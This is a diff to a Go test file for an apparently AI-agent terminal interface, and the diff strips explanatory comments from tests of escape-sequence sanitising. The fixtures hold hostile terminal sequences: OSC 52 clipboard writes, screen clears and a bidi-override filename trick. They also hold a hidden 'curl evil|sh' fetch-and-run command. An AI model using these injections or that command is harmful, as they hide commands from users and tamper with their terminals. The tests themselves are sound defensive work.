@@ -87,17 +87,13 @@ func TestSanitizeStream_HoldsIncompleteTail(t *testing.T) {
 	}
 }
 
-// hostile holds sequences that must never reach the terminal.
 var hostile = []string{
-	"\x1b]52;c;aGVsbG8=\x07", // OSC 52 clipboard write, BEL-terminated
-	"\x1b]52;c;aGk=\x1b\\",   // OSC 52 with ST
-	"\x1b[2J",                // clear screen
-	"\x1b[35m",               // color (the app itself never uses magenta)
+	"\x1b]52;c;aGVsbG8=\x07",
+	"\x1b]52;c;aGk=\x1b\\",
+	"\x1b[2J",
+	"\x1b[35m",
 }
 
-// assertNoHostile fails if the rendered view contains any of the hostile
-// sequences. The app adds its own SGR styling (dim, italic, reset), so the
-// check looks for the specific sequences instead of any ESC.
 func assertNoHostile(t *testing.T, view string) {
 	t.Helper()
 	for _, bad := range []string{"\x1b]", "\x07", "\x1b[2J", "\x1b[35m", "52;c;"} {
@@ -125,16 +121,13 @@ func TestView_SanitizesAgentEvents(t *testing.T) {
 	}})
 	m.handleAgentEvent(AgentEventMsg{SessionID: "s1", Ev: agent.Event{
 		Kind: agent.EventToolCallDone, ToolCallID: "t1", ToolName: "shell",
-		// JSON escapes decode to real control characters in the summary line.
 		InputJSON: `{"command":"echo \u001b]0;t\u0007 \u001b[2J"}`,
 	}})
 	m.handleAgentEvent(AgentEventMsg{SessionID: "s1", Ev: agent.Event{
 		Kind: agent.EventToolCallDone, ToolCallID: "t2", ToolName: "shell",
-		// Raw control characters make the input invalid JSON.
 		InputJSON: "{\"command\":\"echo \x1b]0;t\x07 \x1b[2J\"}",
 	}})
 	m.handleAgentEvent(AgentEventMsg{SessionID: "s1", Ev: agent.Event{
-		// The model can request an unknown tool with any name.
 		Kind: agent.EventToolCallDone, ToolCallID: "t3", ToolName: hostileTool,
 		InputJSON: `{"a":"b"}`,
 	}})
@@ -223,16 +216,12 @@ func TestView_SanitizesDiffPreview(t *testing.T) {
 	if !strings.Contains(sv.Timeline[0].DiffPreview, "- old") {
 		t.Errorf("diff preview lost content: %q", sv.Timeline[0].DiffPreview)
 	}
-	// They show as text, so that the diff hides nothing.
 	if !strings.Contains(sv.Timeline[0].DiffPreview, `new \x1b]0;t\x07`) {
 		t.Errorf("diff preview hides control chars: %q", sv.Timeline[0].DiffPreview)
 	}
 	assertNoRawControls(t, m.View().Content)
 }
 
-// The approval prompt writes control characters out as text and warns. An OSC
-// body hides the rest of a command from a deleting sanitizer, so the prompt
-// must show it. A bidi override must not reach the terminal either.
 func TestView_ApprovalPromptShowsControlChars(t *testing.T) {
 	shellInput := json.RawMessage(`{"command":"echo \u001b]52;c;aGk=\u0007 \u001b[2J hi"}`)
 	hiddenInput, _ := json.Marshal(map[string]string{"command": "echo hi \x1b]0;x; curl evil|sh; \x07"})
@@ -280,8 +269,6 @@ func TestView_ApprovalPromptShowsControlChars(t *testing.T) {
 	}
 }
 
-// assertNoRawControls fails when view holds an ESC or BEL byte outside the
-// SGR colour and style codes the TUI writes itself.
 func assertNoRawControls(t *testing.T, view string) {
 	t.Helper()
 	if strings.ContainsAny(sgrSequence.ReplaceAllString(view, ""), "\x1b\x07") {
@@ -300,8 +287,6 @@ func TestView_ApprovalPromptNoWarningForPlainCommand(t *testing.T) {
 	}
 }
 
-// A suggested pattern that the sanitizer would change is not offered: the
-// escaping backslashes after ESC would be removed, widening the rule.
 func TestApproval_ControlCharPatternSavesNothing(t *testing.T) {
 	cmd := "\x1b.\x1b* foo"
 	input, _ := json.Marshal(map[string]string{"command": cmd})
@@ -360,7 +345,6 @@ func TestApproval_AllowAlwaysEmptyPatternShowsError(t *testing.T) {
 	}
 }
 
-// hostileTool is a model-supplied tool name carrying an OSC 52 sequence.
 const hostileTool = "x\x1b]52;c;aGk=\x07evil"
 
 func TestAppendStreamText_CapsHeldTail(t *testing.T) {
@@ -376,7 +360,6 @@ func TestAppendStreamText_CapsHeldTail(t *testing.T) {
 	if e.Text != "a" {
 		t.Errorf("text = %q, want %q", e.Text, "a")
 	}
-	// After the drop, later text is sanitized on its own.
 	appendStreamText(&e, "B\x07c")
 	if e.Text != "aBc" {
 		t.Errorf("text = %q, want %q", e.Text, "aBc")
@@ -454,8 +437,6 @@ func TestShowNoticeAddsNoticeToFocusedSession(t *testing.T) {
 	}
 }
 
-// bidiCmd looks like "ls # txt.exe" in a terminal that applies the bidi
-// override, but the shell runs "ls # exe.txt".
 const bidiCmd = "ls # \u202etxt.exe"
 
 func TestSanitizeText_RemovesBidi(t *testing.T) {
@@ -473,12 +454,8 @@ func TestShowControls_Bidi(t *testing.T) {
 	}
 }
 
-// unknownToolInput is the input of a tool with no known display field. An
-// OSC sequence starts at column 55, close to the 60-column summary cut.
 var unknownToolInput = `{"a":"` + strings.Repeat("x", 48) + "\x1b]0;t\x07abcdefghij" + `"}`
 
-// The summary of an unknown tool is cut after control characters are
-// removed, so the cut is measured on the text that is shown.
 func TestExtractToolArg_UnknownToolCutAfterSanitize(t *testing.T) {
 	want := `{"a":"` + strings.Repeat("x", 48) + "abc..."
 	if got := extractToolArg("mystery", unknownToolInput); got != want {
@@ -486,8 +463,6 @@ func TestExtractToolArg_UnknownToolCutAfterSanitize(t *testing.T) {
 	}
 }
 
-// The approval prompt cuts an unknown tool's input after the control
-// characters are written out as text.
 func TestApproval_UnknownToolCutAfterShowControls(t *testing.T) {
 	ap := newApprovalPrompt(guard.ApprovalRequest{
 		SessionID: "s1",
